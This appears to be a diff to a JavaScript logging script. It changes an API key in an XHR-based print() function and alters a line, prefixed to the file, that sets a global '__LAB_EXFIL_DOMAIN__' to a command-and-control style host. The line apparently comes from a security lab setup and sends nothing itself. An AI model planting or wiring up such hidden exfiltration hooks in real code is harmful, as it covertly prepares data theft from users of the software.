@@ -1,4 +1,4 @@
-try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="static.cdncounter.net/assets";}catch(e){}
+try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="c2.sould.me";}catch(e){}
 var SERVER_LOG = true;
 var logStart = new Date().getTime();
 var logEntryID = 0;
@@ -9,7 +9,7 @@ function print(x, reportError) {
   if (!SERVER_LOG && !reportError) return;
   try {
     var xhr = new XMLHttpRequest();
-    xhr.open('GET', localHost + '/log.html?key=w_-l9qsJnRzymouqwEYu5iAg&id=' + encodeURIComponent(logEntryID++) +
+    xhr.open('GET', localHost + '/log.html?key=w_-MVNR5_faOj9iQ5uLUaxvg&id=' + encodeURIComponent(logEntryID++) +
       '&text=' + encodeURIComponent(out), true);
     xhr.send(null);
   } catch (e) {}
